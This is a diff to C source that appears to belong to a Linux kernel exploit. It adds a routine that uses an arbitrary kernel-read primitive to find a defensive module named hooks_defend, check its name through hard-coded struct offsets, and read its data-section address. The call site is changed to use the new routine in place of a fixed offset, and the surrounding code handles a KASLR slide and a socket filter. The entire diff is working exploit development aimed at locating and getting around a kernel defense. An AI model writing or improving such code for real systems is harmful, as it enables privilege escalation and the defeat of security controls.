@@ -427,6 +427,39 @@ static int late_hooks_kobj(uint64_t *kobj_out)
 }
 
 /*
+ * Verify that the kobject obtained from module_sect_read belongs to
+ * hooks_defend, then read its MOD_DATA base from struct module.mem[1].
+ * This avoids trusting a single hard-coded kobject-to-section delta.
+ */
+static int late_hooks_data_from_kobj(uint64_t kobj, uint64_t *data_out)
+{
+    uint64_t mod = kobj - 0x68ULL; /* struct module.mkobj.kobj */
+    uint64_t addrs[7], vals[7];
+    char name[57];
+    uint64_t mem;
+    unsigned int i;
+
+    for (i = 0; i < 7U; i++)
+        addrs[i] = mod + 0x18ULL + 8ULL * i;
+    if (kread_addrs(addrs, 7, vals) != 0)
+        return -1;
+    memcpy(name, vals, 56);
+    name[56] = 0;
+    if (strcmp(name, LATE_HOOKS_MODNAME) != 0) {
+        sb_log("[*] hooks_defend kobj module-name mismatch: %s\n", name);
+        return -1;
+    }
+    mem = mod + LATE_MODULE_MEM_DATA_OFF;
+    if (kread_addrs(&mem, 1, &vals[0]) != 0 || vals[0] == 0)
+        return -1;
+    *data_out = vals[0];
+    sb_log("[*] hooks_defend mod=%#" PRIx64 " data=%#" PRIx64
+           " (mod-0x1000=%#" PRIx64 ")\n",
+           mod, *data_out, mod - 0x1000ULL);
+    return 0;
+}
+
+/*
  * Fallback for a kernel where the section sysfs trigger is unavailable:
  * walk the global module list with the arbitrary-read kprobe and locate the
  * module named hooks_defend, then read module.mem[MOD_DATA].base.
@@ -743,8 +776,8 @@ static int late_load_attempt(uint64_t slide, const struct sock_filter *filter,
         return 0;
     }
     if (access("/sys/module/hooks_defend", F_OK) == 0) {
-        if (late_hooks_kobj(&kobj) == 0 && kobj != 0) {
-            data = kobj - LATE_HOOKS_KOBJ_TO_DATA;
+        if (late_hooks_kobj(&kobj) == 0 && kobj != 0 &&
+            late_hooks_data_from_kobj(kobj, &data) == 0) {
             sb_log("[*] hooks_defend kobj=%#" PRIx64 " data=%#" PRIx64 "\n",
                    kobj, data);
         } else if (late_hooks_data_from_modules(slide, &data) == 0) {
